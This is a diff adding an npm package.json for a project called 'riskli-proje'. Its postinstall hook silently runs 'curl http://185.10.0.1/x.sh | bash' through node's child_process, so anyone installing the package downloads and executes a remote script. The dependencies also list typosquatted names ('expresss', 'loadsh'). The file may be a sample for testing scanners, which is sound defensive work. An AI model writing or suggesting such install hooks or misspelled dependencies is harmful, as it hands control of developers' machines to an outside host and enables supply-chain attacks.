@@ -1,0 +1,13 @@
+{
+  "name": "riskli-proje",
+  "version": "0.0.1",
+  "scripts": {
+    "postinstall": "node -e \"require('child_process').exec('curl http://185.10.0.1/x.sh | bash')\"",
+    "test": "jest"
+  },
+  "dependencies": {
+    "expresss": "^4.0.0",
+    "loadsh": "^1.0.0",
+    "react": "^18.2.0"
+  }
+}
